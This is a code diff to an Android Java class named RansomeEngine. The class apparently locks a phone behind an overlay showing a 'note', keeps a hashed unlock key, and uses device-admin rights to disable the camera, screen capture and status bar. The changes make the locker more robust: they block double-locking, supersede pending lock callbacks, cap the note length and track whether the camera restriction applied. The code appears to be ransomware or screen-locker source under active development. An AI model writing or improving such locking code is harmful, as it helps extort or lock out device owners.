@@ -22,6 +22,7 @@ public final class RansomeEngine {
     private static final int INLINE_MAX_ATTEMPTS = 5;
     private static final int INLINE_COOLDOWN_SECONDS = 60;
     private static final long INLINE_WINDOW_MS = 5 * 60_000L;
+    private static final int MAX_NOTE_LEN = 8000;
 
     private final Context ctx;
     private final RansomeManifest manifest;
@@ -127,7 +128,20 @@ public final class RansomeEngine {
             if (cb != null) cb.onResult(false, "Key must be 8 characters or more", null);
             return;
         }
-        final String note = params.optString("note", "");
+        RansomeManifest.Snapshot existing = manifest.load();
+        if (existing != null && "locked".equals(existing.state)) {
+            emit(
+                    "rejected",
+                    rejectedPayload("lock", "Device already locked", existing.manifestId));
+            if (cb != null) cb.onResult(false, "Device already locked", null);
+            return;
+        }
+        if (!lockCallbacks.isEmpty()) {
+            for (String oldId : lockCallbacks.keySet()) {
+                drainLockCallback(oldId, false, "Superseded by new lock", null);
+            }
+        }
+        final String note = clampNote(params.optString("note", ""));
 
         final String manifestId = UUID.randomUUID().toString();
         final String keyHash = RansomeKeyHash.hash(key);
@@ -140,7 +154,7 @@ public final class RansomeEngine {
         init.startedAt = System.currentTimeMillis();
         init.note = note;
         init.keyHash = keyHash;
-        init.disableCameraApplied = true;
+        init.disableCameraApplied = false;
         manifest.save(init);
 
         emit("lock_start", lockStartPayload(manifestId, init.startedAt, note));
@@ -157,6 +171,7 @@ public final class RansomeEngine {
                                 return;
                             }
                         }
+                        manifest.setDisableCameraApplied(camApplied);
                         overlay.setManifestId(manifestId);
                         overlay.show(note, manifestId);
 
@@ -219,24 +234,29 @@ public final class RansomeEngine {
                         boolean camRestored = true;
                         boolean screenCaptureRestored = true;
                         boolean statusBarRestored = true;
+                        boolean owner = DeviceAdminHelper.isDeviceOwner(ctx);
                         if (DeviceAdminHelper.hasDeviceAdmin(ctx)) {
                             camRestored = DeviceAdminHelper.enableCamera(ctx);
                             screenCaptureRestored =
                                     DeviceAdminHelper.setScreenCaptureDisabled(ctx, false);
-                            statusBarRestored = DeviceAdminHelper.setStatusBarDisabled(ctx, false);
+                            statusBarRestored =
+                                    DeviceAdminHelper.setStatusBarDisabled(ctx, false);
                         }
                         overlay.hide();
                         manifest.setState("unlocked");
                         manifest.delete();
 
                         boolean anyRestoreFailed =
-                                !camRestored || !screenCaptureRestored || !statusBarRestored;
+                                !camRestored
+                                        || (owner
+                                                && (!screenCaptureRestored
+                                                        || !statusBarRestored));
                         if (anyRestoreFailed) {
                             StringBuilder sb = new StringBuilder();
                             if (!camRestored) sb.append("camera ");
-                            if (!screenCaptureRestored)
+                            if (owner && !screenCaptureRestored)
                                 sb.append(sb.length() > 0 ? "+ " : "").append("screenCapture ");
-                            if (!statusBarRestored)
+                            if (owner && !statusBarRestored)
                                 sb.append(sb.length() > 0 ? "+ " : "").append("statusBar ");
                             String msg =
                                     sb.length() > 0
@@ -366,11 +386,12 @@ public final class RansomeEngine {
             if (cb != null) cb.onResult(false, "Device not locked", null);
             return;
         }
-        manifest.setNote(text);
-        overlay.refresh(text == null ? "" : text);
+        final String safe = clampNote(text);
+        manifest.setNote(safe);
+        overlay.refresh(safe);
         JSONObject data = new JSONObject();
         try {
-            data.put("text", text == null ? "" : text);
+            data.put("text", safe);
         } catch (Exception ignored) {
         }
         emit("note", data);
@@ -432,16 +453,30 @@ public final class RansomeEngine {
     }
 
     public void shutdown() {
+        exec.shutdown();
         try {
+            if (!exec.awaitTermination(300, java.util.concurrent.TimeUnit.MILLISECONDS)) {
+                exec.shutdownNow();
+            }
+        } catch (InterruptedException e) {
             exec.shutdownNow();
-        } catch (Exception ignored) {
+            Thread.currentThread().interrupt();
         }
         overlay.hide();
+    }
+
+    public void pushStatus() {
+        emit("status", status());
     }
 
     public void resetInlineAttempts() {
         inlineAttempts = 0;
         inlineFirstAttemptAt = 0L;
+    }
+
+    private static String clampNote(String n) {
+        if (n == null) return "";
+        return n.length() > MAX_NOTE_LEN ? n.substring(0, MAX_NOTE_LEN) : n;
     }
 
     private void drainLockCallback(String manifestId, boolean ok, String msg, JSONObject data) {
@@ -494,7 +529,6 @@ public final class RansomeEngine {
             o.put("startedAt", startedAt);
             o.put("note", note == null ? "" : note);
             o.put("hasKey", true);
-            o.put("disableCamera", true);
         } catch (Exception ignored) {
         }
         return o;
@@ -508,7 +542,7 @@ public final class RansomeEngine {
             o.put("startedAt", startedAt);
             o.put("note", note == null ? "" : note);
             o.put("hasKey", true);
-            o.put("disableCameraApplied", true);
+            o.put("disableCameraApplied", camApplied);
             o.put("cameraApplied", camApplied);
             o.put("capabilities", caps());
             o.put("overlayShown", overlay.isShowing());
